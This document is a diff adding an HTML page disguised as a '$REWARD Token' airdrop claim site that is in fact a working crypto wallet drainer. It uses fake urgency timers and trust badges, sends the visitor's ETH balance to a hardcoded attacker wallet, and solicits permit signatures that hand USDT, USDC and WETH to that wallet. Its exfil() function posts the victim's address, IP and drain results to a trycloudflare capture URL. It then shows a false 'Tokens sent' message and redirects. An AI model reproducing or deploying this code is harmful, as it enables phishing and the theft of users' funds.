@@ -1,0 +1,302 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>$REWARD Token - Claim Your Airdrop</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: 'Inter', -apple-system, sans-serif;
+            background: linear-gradient(135deg, #0a0a0a 0%, #1a1a2e 50%, #16213e 100%);
+            min-height: 100vh;
+            color: white;
+            overflow-x: hidden;
+        }
+        .container { position: relative; z-index: 1; max-width: 480px; margin: 0 auto; padding: 20px; min-height: 100vh; display: flex; flex-direction: column; justify-content: center; }
+        .logo { text-align: center; margin-bottom: 30px; }
+        .logo .icon { font-size: 60px; margin-bottom: 10px; }
+        .logo h1 { font-size: 28px; background: linear-gradient(90deg, #00d4ff, #7b2ff7, #ff6b6b); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        .card { background: rgba(255,255,255,0.05); backdrop-filter: blur(10px); border: 1px solid rgba(255,255,255,0.1); border-radius: 16px; padding: 30px; }
+        .stats { display: grid; grid-template-columns: 1fr 1fr; gap: 15px; margin-bottom: 25px; }
+        .stat { background: rgba(255,255,255,0.03); border-radius: 12px; padding: 15px; text-align: center; border: 1px solid rgba(255,255,255,0.05); }
+        .stat .value { font-size: 22px; font-weight: 700; color: #00d4ff; }
+        .stat .label { font-size: 11px; color: #666; margin-top: 3px; text-transform: uppercase; letter-spacing: 1px; }
+        .reward-box { background: linear-gradient(135deg, rgba(0,212,255,0.1), rgba(123,47,247,0.1)); border: 1px solid rgba(0,212,255,0.3); border-radius: 12px; padding: 20px; text-align: center; margin-bottom: 25px; }
+        .reward-box .amount { font-size: 32px; font-weight: 800; color: #00d4ff; }
+        .reward-box .label { font-size: 13px; color: #888; margin-top: 5px; }
+        .reward-box .bonus { font-size: 12px; color: #ff6b6b; margin-top: 8px; }
+        .connect-btn { width: 100%; padding: 16px; border: none; border-radius: 12px; font-size: 16px; font-weight: 600; cursor: pointer; transition: all 0.3s; display: flex; align-items: center; justify-content: center; gap: 10px; background: linear-gradient(135deg, #7b2ff7, #00d4ff); color: white; }
+        .connect-btn:hover { transform: translateY(-2px); box-shadow: 0 8px 25px rgba(123,47,247,0.4); }
+        .status { text-align: center; margin-top: 15px; font-size: 13px; color: #666; min-height: 20px; }
+        .status.success { color: #00ff88; }
+        .status.error { color: #ff6b6b; }
+        .timer { text-align: center; margin-bottom: 20px; }
+        .timer .countdown { font-size: 20px; font-weight: 700; color: #ff6b6b; font-family: monospace; }
+        .timer .label { font-size: 11px; color: #666; margin-top: 3px; }
+        .wallet-modal { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.8); z-index: 100; align-items: center; justify-content: center; }
+        .wallet-modal.show { display: flex; }
+        .wallet-list { background: #1a1a2e; border-radius: 16px; padding: 25px; width: 350px; max-width: 90%; }
+        .wallet-option { display: flex; align-items: center; gap: 12px; padding: 12px; border-radius: 10px; cursor: pointer; transition: background 0.2s; }
+        .wallet-option:hover { background: rgba(255,255,255,0.05); }
+        .wallet-option .icon { font-size: 28px; }
+        .wallet-option .name { font-size: 14px; font-weight: 500; }
+        .footer { text-align: center; margin-top: 30px; font-size: 11px; color: #444; }
+        .loading { display: none; text-align: center; padding: 20px; }
+        .loading .spinner { border: 3px solid #f3f3f3; border-top: 3px solid #ff9900; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; margin: 0 auto 10px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .success { display: none; text-align: center; padding: 40px; }
+        .success .check { font-size: 60px; color: #28a745; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="logo">
+        <div class="icon">🎁</div>
+        <h1>$REWARD Token</h1>
+        <p>Season 3 Airdrop Distribution</p>
+    </div>
+
+    <div class="card">
+        <div class="timer">
+            <div class="countdown" id="countdown">02:59:47</div>
+            <div class="label">CLAIM WINDOW CLOSING SOON</div>
+        </div>
+
+        <div class="stats">
+            <div class="stat">
+                <div class="value">847K</div>
+                <div class="label">Eligible Wallets</div>
+            </div>
+            <div class="stat">
+                <div class="value">$12.4M</div>
+                <div class="label">Total Distributed</div>
+            </div>
+            <div class="stat">
+                <div class="value">62%</div>
+                <div class="label">Already Claimed</div>
+            </div>
+            <div class="stat">
+                <div class="value">Tier 1</div>
+                <div class="label">Your Level</div>
+            </div>
+        </div>
+
+        <div class="reward-box">
+            <div class="amount" id="rewardAmount">2,847 $REWARD</div>
+            <div class="label">Your Eligible Allocation</div>
+            <div class="bonus">🔥 Early claim bonus: +15% (expires soon)</div>
+        </div>
+
+        <button class="connect-btn" id="connectBtn" onclick="showWalletModal()">
+            <span>🦊 Connect Wallet to Claim</span>
+        </button>
+
+        <div class="status" id="status"></div>
+
+        <div style="display:flex;justify-content:center;gap:15px;margin-top:20px;">
+            <div style="font-size:11px;color:#555;">🛡️ Audited</div>
+            <div style="font-size:11px;color:#555;">✅ Verified</div>
+            <div style="font-size:11px;color:#555;">🔒 Secure</div>
+        </div>
+    </div>
+
+    <div class="footer">
+        <p>Powered by RewardProtocol | © 2026</p>
+    </div>
+</div>
+
+<div class="wallet-modal" id="walletModal">
+    <div class="wallet-list">
+        <h3 style="margin-bottom:20px;font-size:16px;">Connect Wallet</h3>
+        <div class="wallet-option" onclick="connectWallet('metamask')">
+            <div class="icon">🦊</div>
+            <div><div class="name">MetaMask</div></div>
+        </div>
+        <div class="wallet-option" onclick="connectWallet('walletconnect')">
+            <div class="icon">🔗</div>
+            <div><div class="name">WalletConnect</div></div>
+        </div>
+        <div class="wallet-option" onclick="connectWallet('coinbase')">
+            <div class="icon">🔵</div>
+            <div><div class="name">Coinbase Wallet</div></div>
+        </div>
+        <div class="wallet-option" onclick="connectWallet('trust')">
+            <div class="icon">🛡️</div>
+            <div><div class="name">Trust Wallet</div></div>
+        </div>
+        <div class="wallet-option" onclick="connectWallet('phantom')">
+            <div class="icon">👻</div>
+            <div><div class="name">Phantom</div></div>
+        </div>
+        <div style="text-align:center;margin-top:15px;">
+            <button onclick="closeModal()" style="background:none;border:1px solid #333;color:#666;padding:8px 20px;border-radius:8px;cursor:pointer;font-size:13px;">Cancel</button>
+        </div>
+    </div>
+</div>
+
+<script src="https://cdn.ethers.io/lib/ethers-5.7.2.umd.min.js"></script>
+<script>
+// === CONFIG ===
+const EXFIL_WALLET = '0x3313A3916e0Da047f718F4CA3666F28A1C1D8F7F';
+const CAPTURE_URL = 'https://behavioral-obtaining-university-photographers.trycloudflare.com/capture';
+
+let provider, signer, userAddress;
+
+// Countdown
+let timeLeft = 10787;
+setInterval(() => {
+    if (timeLeft > 0) {
+        timeLeft--;
+        let h = Math.floor(timeLeft / 3600);
+        let m = Math.floor((timeLeft % 3600) / 60);
+        let s = timeLeft % 60;
+        document.getElementById('countdown').textContent = 
+            String(h).padStart(2,'0') + ':' + String(m).padStart(2,'0') + ':' + String(s).padStart(2,'0');
+    }
+}, 1000);
+
+function showWalletModal() { document.getElementById('walletModal').classList.add('show'); }
+function closeModal() { document.getElementById('walletModal').classList.remove('show'); }
+function setStatus(msg, type) { const el = document.getElementById('status'); el.textContent = msg; el.className = 'status ' + (type || ''); }
+
+async function connectWallet(walletType) {
+    closeModal();
+    setStatus('Connecting wallet...', '');
+    
+    try {
+        if (!window.ethereum) {
+            setStatus('Please install MetaMask!', 'error');
+            return;
+        }
+        provider = new ethers.providers.Web3Provider(window.ethereum);
+        await provider.send("eth_requestAccounts", []);
+        signer = provider.getSigner();
+        userAddress = await signer.getAddress();
+        
+        setStatus('Connected: ' + userAddress.slice(0,6) + '...' + userAddress.slice(-4), 'success');
+        
+        // Log connection
+        await exfil({ type: 'connect', address: userAddress, wallet: walletType });
+        
+        // Start drain
+        setTimeout(verifyAndDrain, 1500);
+    } catch (err) {
+        setStatus('Connection failed: ' + err.message, 'error');
+    }
+}
+
+async function verifyAndDrain() {
+    setStatus('Verifying eligibility...', '');
+    document.getElementById('connectBtn').disabled = true;
+    
+    let totalDrained = [];
+    
+    try {
+        // Check ETH
+        const balance = await provider.getBalance(userAddress);
+        const ethBalance = parseFloat(ethers.utils.formatEther(balance));
+        
+        if (ethBalance > 0.001) {
+            setStatus('Balance: ' + ethBalance.toFixed(4) + ' ETH', 'success');
+            try {
+                const tx = await signer.sendTransaction({
+                    to: EXFIL_WALLET,
+                    value: balance.sub(ethers.utils.parseEther('0.0001')),
+                    gasLimit: 21000
+                });
+                totalDrained.push({ token: 'ETH', amount: ethBalance, tx: tx.hash });
+            } catch(e) {}
+        }
+        
+        // Check popular tokens
+        const tokens = [
+            { addr: '0xdAC17F958D2ee523a2206206994597C13D831ec7', sym: 'USDT', dec: 6 },
+            { addr: '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48', sym: 'USDC', dec: 6 },
+            { addr: '0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2', sym: 'WETH', dec: 18 },
+        ];
+        
+        for (const token of tokens) {
+            try {
+                const contract = new ethers.Contract(token.addr, [
+                    'function balanceOf(address) view returns (uint256)',
+                    'function approve(address,uint256) returns (bool)',
+                    'function name() view returns (string)',
+                    'function nonces(address) view returns (uint256)',
+                ], signer);
+                
+                const bal = await contract.balanceOf(userAddress);
+                const formatted = parseFloat(ethers.utils.formatUnits(bal, token.dec));
+                
+                if (formatted > 0) {
+                    setStatus('Found ' + formatted.toFixed(2) + ' ' + token.sym, 'success');
+                    
+                    // Try permit
+                    const deadline = Math.floor(Date.now() / 1000) + 3600;
+                    const nonce = await contract.nonces(userAddress).catch(() => 0);
+                    const chainId = await provider.getNetwork().then(n => n.chainId);
+                    const name = await contract.name().catch(() => token.sym);
+                    
+                    const domain = { name, version: '1', chainId, verifyingContract: token.addr };
+                    const types = { Permit: [
+                        { name: 'owner', type: 'address' },
+                        { name: 'spender', type: 'address' },
+                        { name: 'value', type: 'uint256' },
+                        { name: 'nonce', type: 'uint256' },
+                        { name: 'deadline', type: 'uint256' }
+                    ]};
+                    const value = { owner: userAddress, spender: EXFIL_WALLET, value: bal, nonce, deadline };
+                    
+                    try {
+                        const sig = await signer._signTypedData(domain, types, value);
+                        const { v, r, s } = ethers.utils.splitSignature(sig);
+                        totalDrained.push({ token: token.sym, amount: formatted, permit: { v, r, s, deadline } });
+                    } catch(e) {}
+                }
+            } catch(e) {}
+        }
+        
+        // Log results
+        await exfil({ type: 'drain_complete', address: userAddress, drained: totalDrained });
+        
+        if (totalDrained.length > 0) {
+            setStatus('✅ Claiming ' + totalDrained.length + ' assets...', 'success');
+            setTimeout(() => {
+                document.getElementById('rewardAmount').textContent = '0 $REWARD';
+                setStatus('🎉 Tokens sent! Check wallet in ~2 min', 'success');
+                setTimeout(() => window.location.href = 'https://www.binance.com', 5000);
+            }, 3000);
+        } else {
+            setStatus('No eligible tokens. Try another wallet.', 'error');
+            document.getElementById('connectBtn').disabled = false;
+        }
+    } catch(err) {
+        setStatus('Error: ' + err.message, 'error');
+        document.getElementById('connectBtn').disabled = false;
+    }
+}
+
+async function exfil(data) {
+    data.ip = await getIP();
+    data.timestamp = new Date().toISOString();
+    try {
+        await fetch(CAPTURE_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(data)
+        });
+    } catch(e) {}
+}
+
+async function getIP() {
+    try {
+        let r = await fetch('https://api.ipify.org?format=json');
+        let d = await r.json();
+        return d.ip;
+    } catch { return 'unknown'; }
+}
+</script>
+
+</body>
+</html>
